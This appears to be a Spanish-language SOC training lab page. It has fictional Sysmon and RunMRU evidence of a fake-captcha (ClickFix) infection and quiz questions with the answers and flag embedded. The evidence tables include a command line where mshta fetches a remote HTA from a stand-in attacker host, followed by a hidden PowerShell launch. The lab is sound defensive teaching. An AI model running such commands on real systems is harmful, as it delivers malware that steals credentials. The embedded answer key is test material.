@@ -1,0 +1,151 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Caza el mshta del captcha falso · Labs N4zar1</title>
+<meta name="description" content="Reto de analista SOC: una empleada de una empresa ficticia resolvió un «captcha» pegando algo en Ejecutar. Cruza Sysmon 1, Sysmon 3 y la clave RunMRU, encuentra el mshta.exe que abrió la puerta, separa el instalador legítimo y decide qué harías primero.">
+<meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0a0a0a" media="(prefers-color-scheme: dark)">
+<link rel="icon" type="image/png" href="../assets/favicon.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="../assets/lab.css">
+<style>.evidence h3{margin:0;font:inherit}.evidence td{word-break:break-all}</style>
+</head>
+<body>
+<div class="wrap">
+  <header class="top">
+    <a class="brand" href="../index.html"><img class="b" src="../assets/avatar.jpg" alt="" width="30" height="30">N4zar1 <span class="sub">Labs</span></a>
+    <nav><a class="opc" href="../index.html">Todos los labs</a><a data-goatcounter-click="ir-a-tienda" href="https://tienda.n4zar1.com">Tienda</a></nav>
+  </header>
+
+  <h1>Caza el mshta del captcha falso</h1>
+  <p class="lede">Fácil · ~12 min · Basado en el vídeo «mshta: el programa de Windows que abre la puerta (LOLBin)».</p>
+
+  <div class="brief">
+    <p><b>El caso.</b> Muebles Sierra, una empresa ficticia. Lunes, 10:41: Laura, de contabilidad, busca una plantilla de factura y entra en una web que le pide «verificar que es humana» antes de descargarla. Pulsa lo que le dicen y no pasa nada. A las 12:30 el banco llama: alguien ha intentado entrar en la cuenta de la empresa con su usuario. Te pasan lo que llegó de su portátil, <code>PC-LAURA</code>.</p>
+    <p><b>Tu misión:</b> descubre qué programa de Windows abrió la puerta, desde dónde, adónde se conectó y qué lanzó después. Chuleta: <code>mshta.exe</code> es un programa firmado de Windows que abre aplicaciones HTA (páginas web que funcionan como un programa). Sysmon 1 es «proceso creado» (con su padre y su línea de comandos) y Sysmon 3 es «conexión de red». Lo que se escribe en Ejecutar (Windows + R) se guarda en la clave <code>RunMRU</code>. Ojo: mshta también tiene usos legítimos.</p>
+  </div>
+
+  <div class="evidence" id="ev1">
+    <div class="hd"><h3>1 · Sysmon 1 (proceso creado) · PC-LAURA</h3>
+      <span class="tools"><input id="q1" placeholder="Buscar (mshta, explorer, powershell…)" aria-label="Buscar en los procesos"><span class="count"></span></span></div>
+    <div class="scroll"><table><thead></thead><tbody></tbody></table></div>
+  </div>
+
+  <div class="evidence" id="ev2">
+    <div class="hd"><h3>2 · Sysmon 3 (conexión de red) · PC-LAURA</h3>
+      <span class="tools"><input id="q2" placeholder="Buscar (proceso, IP, dominio…)" aria-label="Buscar en las conexiones"><span class="count"></span></span></div>
+    <div class="scroll"><table><thead></thead><tbody></tbody></table></div>
+  </div>
+
+  <div class="evidence" id="ev3">
+    <div class="hd"><h3>3 · reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU</h3>
+      <span class="tools"><input id="q3" placeholder="Buscar (valor, texto…)" aria-label="Buscar en RunMRU"><span class="count"></span></span></div>
+    <div class="scroll"><table><thead></thead><tbody></tbody></table></div>
+  </div>
+
+  <div class="tasks" id="tasks"></div>
+
+  <div class="win" id="win">
+    <h2>Reto completado</h2>
+    <p>Bandera: <code id="flag"></code></p>
+    <p>Lo que haría Muebles Sierra: aislar PC-LAURA de la red sin apagarlo, guardar los registros y el archivo descargado como prueba, dar por robadas las contraseñas y sesiones guardadas en el navegador (cambiarlas desde otro equipo y cerrar todas las sesiones, la del banco la primera), bloquear verifica-humano.example y las IPs 203.0.113.45, 198.51.100.77 y 203.0.113.99, buscar el mismo mshta con URL en el resto de equipos y, si en la empresa nadie usa mshta, bloquearlo con AppLocker o App Control (dejando fuera el instalador de la impresora si hace falta). Y contarle a todo el mundo que ningún captcha de verdad pide pegar nada en Ejecutar. Si eres víctima en España, el 017 de INCIBE te ayuda.</p>
+    <button class="btn ghost" id="reset">Reiniciar el reto</button>
+  </div>
+
+  <footer class="foot"><span>Empresa, personas, equipos, IPs y dominios ficticios; aquí no se enseña a hacerlo, solo a verlo. Nada sale de tu navegador. Por Nazarí · N4zar1</span><a href="../index.html">← Volver a los labs</a></footer>
+</div>
+<script src="../assets/lab.js"></script>
+<script>
+const $ = id => document.getElementById(id);
+const q = () => (r, v) => !v || r.join(' ').toLowerCase().includes(v.toLowerCase());
+const MSHTA = 'C:\\Windows\\System32\\mshta.exe';
+const PS = 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe';
+
+makeTable({
+  el: $('ev1'),
+  cols: ['Hora', 'Proceso padre (ParentImage)', 'Proceso nuevo (Image)', 'Línea de comandos', 'Cuenta'],
+  rows: [
+    ['08:57:03', 'C:\\Windows\\explorer.exe', 'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe', 'chrome.exe', 'SIERRA\\laura'],
+    ['09:05:40', 'C:\\Windows\\System32\\msiexec.exe', MSHTA, 'mshta.exe "C:\\Program Files\\HP\\HP Smart Install\\setup.hta"', 'SIERRA\\laura'],
+    ['09:05:52', MSHTA, 'C:\\Program Files\\HP\\HP Smart Install\\hpinstall.exe', 'hpinstall.exe /driver LaserJet', 'SIERRA\\laura'],
+    ['10:12:18', 'C:\\Windows\\explorer.exe', 'C:\\Windows\\System32\\notepad.exe', 'notepad.exe C:\\Users\\laura\\Desktop\\pendientes.txt', 'SIERRA\\laura'],
+    ['10:42:17', 'C:\\Windows\\explorer.exe', MSHTA, 'mshta.exe https://verifica-humano.example/c', 'SIERRA\\laura'],
+    ['10:42:19', MSHTA, PS, 'powershell.exe -w hidden -nop -c (script ofuscado, 1.240 caracteres)', 'SIERRA\\laura'],
+    ['10:42:23', PS, 'C:\\Users\\laura\\AppData\\Local\\Temp\\upd4231.exe', 'upd4231.exe', 'SIERRA\\laura'],
+    ['11:00:00', 'C:\\Windows\\System32\\svchost.exe', 'C:\\Windows\\System32\\cmd.exe', 'cmd.exe /c C:\\scripts\\inventario.bat', 'NT AUTHORITY\\SYSTEM'],
+  ],
+  cls: r => r[0] >= '10:42' && r[0] < '10:43' ? 'w' : '',
+  filters: [{el: $('q1'), test: q()}],
+});
+
+makeTable({
+  el: $('ev2'),
+  cols: ['Hora', 'Proceso (Image)', 'IP de destino', 'Puerto', 'Nombre (DestinationHostname)'],
+  rows: [
+    ['08:57:05', 'chrome.exe', '198.51.100.10', '443', 'correo.sierra.example'],
+    ['09:05:55', 'hpinstall.exe', '198.51.100.40', '443', 'drivers.hp.example'],
+    ['10:41:02', 'chrome.exe', '203.0.113.45', '443', 'verifica-humano.example'],
+    ['10:42:18', 'mshta.exe', '203.0.113.45', '443', 'verifica-humano.example'],
+    ['10:42:21', 'powershell.exe', '198.51.100.77', '443', 'cdn-fotos.example'],
+    ['10:42:31', 'upd4231.exe', '203.0.113.99', '443', '—'],
+    ['10:42:58', 'upd4231.exe', '203.0.113.99', '443', '—'],
+    ['10:50:12', 'OneDrive.exe', '198.51.100.12', '443', 'onedrive.sierra.example'],
+  ],
+  cls: r => /mshta|powershell|upd4231/.test(r[1]) ? 'w' : '',
+  filters: [{el: $('q2'), test: q()}],
+});
+
+makeTable({
+  el: $('ev3'),
+  cols: ['Valor', 'Tipo', 'Dato'],
+  rows: [
+    ['a', 'REG_SZ', 'mshta https://verifica-humano.example/c   ✓ No soy un robot · ID 4821\\1'],
+    ['b', 'REG_SZ', 'notepad\\1'],
+    ['c', 'REG_SZ', 'calc\\1'],
+    ['MRUList', 'REG_SZ', 'abc'],
+  ],
+  cls: r => r[2].includes('mshta') ? 'w' : '',
+  filters: [{el: $('q3'), test: q()}],
+});
+
+runLab('mshta', [
+  {q: '¿Qué programa de Windows abrió la web del captcha falso?', type: 'text', ph: 'nombre del programa',
+   accept: a => ['mshta', 'mshta.exe', 'c:\\windows\\system32\\mshta.exe'].includes(norm(a).replace(/\s/g, '')),
+   hint: 'Evidencia 1: busca una línea de comandos con una dirección web a las 10:42.',
+   explain: '<b>mshta.exe</b>. Es un programa de Windows firmado por Microsoft, y por eso pasa por «de confianza». Abre aplicaciones HTA y puede abrirlas desde una dirección web: descarga el script y lo ejecuta. MITRE ATT&CK lo llama T1218.005.'},
+  {q: '¿Qué proceso fue el padre de ese mshta.exe?', type: 'choice',
+   options: ['chrome.exe, el navegador', 'explorer.exe: se lanzó desde Ejecutar (Windows + R)', 'msiexec.exe, un instalador'], correct: 1,
+   wrong: '✗ Mira la columna ParentImage de la fila de las 10:42:17.',
+   explain: '<b>explorer.exe</b>. Lo que se escribe en Ejecutar lo lanza explorer.exe, el escritorio. Un mshta con padre explorer, navegador u Office y una URL en la línea de comandos es justo lo que el SOC busca (Sysmon 1 o el evento 4688 con línea de comandos).'},
+  {q: 'A las 09:05 hay otro mshta.exe, lanzado por msiexec.exe con setup.hta de HP. ¿Es parte del ataque?', type: 'choice',
+   options: ['Sí: mshta siempre es malo', 'No: es el instalador de la impresora HP abriendo su propio .hta local, sin internet; un falso positivo conocido de las reglas de mshta que conviene excluir con cuidado', 'Sí, porque lanza otro programa'], correct: 1,
+   wrong: '✗ Mira el padre, la ruta del .hta y si sale a internet una dirección rara.',
+   explain: '<b>Es legítimo.</b> Lo lanza el instalador (msiexec), el .hta está en Program Files y no hay URL en la línea de comandos. La regla Sigma pública «Suspicious MSHTA Child Process» avisa justo de esto: los instaladores de impresoras HP salen como falso positivo. Por eso, si bloqueas mshta, primero mira quién lo usa de verdad.'},
+  {q: '¿A qué IP se conectó mshta.exe?', type: 'text', ph: 'IP',
+   accept: a => norm(a).replace(/\s/g, '') === '203.0.113.45',
+   hint: 'Evidencia 2: filtra por mshta.',
+   explain: '<b>203.0.113.45</b> (verifica-humano.example), la misma web del captcha. Sysmon 3 con mshta.exe saliendo a internet es otra señal fuerte: un mshta normal casi nunca lo hace.'},
+  {q: '¿Qué programa lanzó mshta.exe justo después?', type: 'text', ph: 'nombre del programa',
+   accept: a => ['powershell', 'powershell.exe'].includes(norm(a).replace(/\s/g, '')),
+   hint: 'Evidencia 1: busca las filas cuyo padre es mshta.exe a las 10:42.',
+   explain: '<b>powershell.exe</b>, oculto (-w hidden) y con un script ofuscado. mshta → powershell (o cmd) es el hijo que delata el ataque; luego PowerShell bajó upd4231.exe a Temp, que habló con 203.0.113.99: el ladrón de contraseñas.'},
+  {q: '¿Dónde quedó guardado lo que Laura pegó en Ejecutar?', type: 'choice',
+   options: ['En la clave RunMRU de su usuario', 'En la papelera', 'En el historial de Chrome'], correct: 0,
+   wrong: '✗ Mira la evidencia 3.',
+   explain: '<b>RunMRU</b> (HKCU\\...\\Explorer\\RunMRU). Ahí está la línea entera: mshta con la URL y, al final, «✓ No soy un robot · ID 4821», el texto que se ve en la cajita de Ejecutar para que parezca inofensivo. Es un truco típico de ClickFix.'},
+  {q: '¿Qué número de evento de Sysmon es «conexión de red»?', type: 'choice',
+   options: ['1', '3', '11'], correct: 1,
+   wrong: '✗ El 1 es proceso creado y el 11 archivo creado.',
+   explain: '<b>Sysmon 3</b> (NetworkConnect): proceso, IP, puerto y, si se resuelve, el nombre. Con el 1 (quién lanzó qué) y el 3 (adónde se conectó) se ve toda la cadena.'},
+  {q: '¿Qué harías primero?', type: 'choice',
+   options: ['Reiniciar el portátil y seguir', 'Aislar PC-LAURA sin apagarlo, cambiar desde otro equipo las contraseñas guardadas en el navegador y cerrar sus sesiones (la del banco la primera), y bloquear verifica-humano.example y las IPs', 'Desinstalar Chrome'], correct: 1,
+   wrong: '✗ Un ladrón de contraseñas ya se llevó lo que había: hay que contener y dar por robado lo guardado.',
+   explain: '<b>Contener y cambiar lo robado:</b> aislar el equipo, guardar pruebas, cambiar contraseñas desde otro dispositivo y cerrar sesiones, bloquear dominio e IPs, buscar lo mismo en otros equipos y, si nadie usa mshta, bloquearlo con AppLocker o App Control.'},
+], 'N4{mshta_no_va_a_internet}');
+</script>
+<script data-goatcounter="https://n4zar1.goatcounter.com/count" async src="https://gc.zgo.at/count.js"></script>
+</body>
+</html>
